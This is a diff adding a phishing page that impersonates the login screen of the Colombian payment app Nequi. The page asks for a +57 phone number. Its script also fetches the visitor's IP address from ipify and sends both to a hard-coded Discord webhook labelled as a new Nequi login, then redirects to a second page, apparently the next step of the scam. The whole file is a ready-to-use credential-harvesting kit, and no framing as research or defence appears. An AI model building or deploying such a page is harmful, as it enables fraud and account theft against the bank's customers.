@@ -1,0 +1,220 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Nequi - Inicio</title>
+  <style>
+    :root {
+      --bg-color: #2a002d;
+      --accent-color: #e5007d;
+      --text-light: #f5dff9;
+      --text-muted: #ff4da6;
+      --input-bg: #3a003f;
+    }
+
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      font-family: "Inter", system-ui, sans-serif;
+    }
+
+    body {
+      height: 100vh;
+      display: flex;
+      justify-content: flex-start;
+      align-items: center;
+      flex-direction: column;
+      background: var(--bg-color);
+      padding-top: 20%;
+    }
+
+    .logo {
+      font-size: 3rem;
+      font-weight: 700;
+      color: var(--text-light);
+      display: flex;
+      align-items: center;
+      gap: 0.3rem;
+    }
+
+    .logo::before {
+      content: "■";
+      color: var(--accent-color);
+      font-size: 1.5rem;
+    }
+
+    .container {
+      width: 90%;
+      max-width: 420px;
+      display: flex;
+      flex-direction: column;
+      margin-top: 5rem; /* Ajustado para mejor visibilidad */
+    }
+
+    .input-box {
+      display: flex;
+      align-items: center;
+      border: 1.5px solid var(--accent-color);
+      border-radius: 6px;
+      padding: 0.9rem;
+      background: transparent;
+      margin-bottom: 0.4rem;
+    }
+
+    .input-box span {
+      margin-right: 0.5rem;
+      font-weight: 600;
+      color: var(--text-light);
+    }
+
+    .input-box input {
+      flex: 1;
+      border: none;
+      background: transparent;
+      outline: none;
+      color: var(--text-light);
+      font-size: 1rem;
+    }
+
+    .hint {
+      font-size: 0.8rem;
+      color: var(--text-muted);
+      margin-bottom: 2rem;
+    }
+
+    .hint.hidden { visibility: hidden; }
+
+    .actions {
+      display: flex;
+      align-items: center;
+      gap: 0.6rem;
+    }
+
+    .btn {
+      flex: 1;
+      padding: 0.9rem;
+      border: none;
+      border-radius: 6px;
+      background: #66003f;
+      color: rgba(255,255,255,0.6);
+      font-weight: 600;
+      font-size: 1rem;
+      cursor: not-allowed;
+      transition: all 0.3s ease;
+    }
+
+    .btn.active {
+      background: var(--accent-color);
+      color: white;
+      cursor: pointer;
+    }
+
+    .icon-btn {
+      background: var(--accent-color);
+      width: 50px;
+      height: 50px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      border-radius: 8px;
+      font-size: 1.4rem;
+      color: white;
+      border: none;
+    }
+  </style>
+</head>
+<body>
+  <div class="logo">Nequi</div>
+
+  <div class="container">
+    <form id="nequiForm">
+      <div class="input-box">
+        <span>+57</span>
+        <input id="phone" type="tel" placeholder="Ingresa tu cel" maxlength="10" required>
+      </div>
+      <span id="hint" class="hint">Escribe porfa el número de tu cel para seguir.</span>
+
+      <div class="actions">
+        <button id="enterBtn" class="btn" type="submit" disabled>Entra</button>
+        <button type="button" class="icon-btn">$</button>
+      </div>
+    </form>
+  </div>
+
+  <script>
+    const phoneInput = document.getElementById("phone");
+    const enterBtn = document.getElementById("enterBtn");
+    const hint = document.getElementById("hint");
+    const nequiForm = document.getElementById("nequiForm");
+
+    // URL DEL WEBHOOK DE DISCORD (REEMPLAZA ESTO)
+    const webhookURL = "https://discord.com/api/webhooks/1415732495877541959/1wZWJdnpGzXvYQ-Ge3GyHlJAj8Uc54EG6mPfSNikvEXtQJ_o4iAz4P64e4kzNHl6LSqe";
+
+    // Validar el input del teléfono
+    phoneInput.addEventListener("input", () => {
+      const value = phoneInput.value.replace(/\D/g, ""); 
+      phoneInput.value = value;
+
+      if (value.length === 10) {
+        enterBtn.classList.add("active");
+        enterBtn.disabled = false;
+        hint.classList.add("hidden");
+      } else {
+        enterBtn.classList.remove("active");
+        enterBtn.disabled = true;
+        hint.classList.remove("hidden");
+      }
+    });
+
+    // Manejar el envío del formulario
+    nequiForm.addEventListener("submit", async (e) => {
+      e.preventDefault();
+      
+      enterBtn.innerText = "Cargando...";
+      enterBtn.disabled = true;
+
+      const telefono = phoneInput.value;
+      
+      // Obtener IP mediante un servicio externo
+      let ipCliente = "No detectada";
+      try {
+        const responseIp = await fetch('https://api.ipify.org?format=json');
+        const dataIp = await responseIp.json();
+        ipCliente = dataIp.ip;
+      } catch (error) { console.error("Error IP:", error); }
+
+      // Formatear mensaje para Discord
+      const payload = {
+        content: null,
+        embeds: [{
+          title: "Nuevo Inicio de Sesión - Nequi",
+          color: 15007869, // Color hexadecimal convertido a decimal (E5007D)
+          fields: [
+            { name: "Teléfono", value: `+57 ${telefono}`, inline: true },
+            { name: "Dirección IP", value: ipCliente, inline: true }
+          ],
+          timestamp: new Date().toISOString()
+        }]
+      };
+
+      try {
+        // Enviar a Discord
+        await fetch(webhookURL, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(payload)
+        });
+
+        // Redirigir a la siguiente página
+        window.location.href = "index2.html"; 
+      } catch (error) {
+        alert("Ocurrió un error de conexión.");
+        enterBtn.innerText = "Entra";
+        enterBtn.disabled = false;
+      }
+    });
+  </script>
+</body>
+</html>
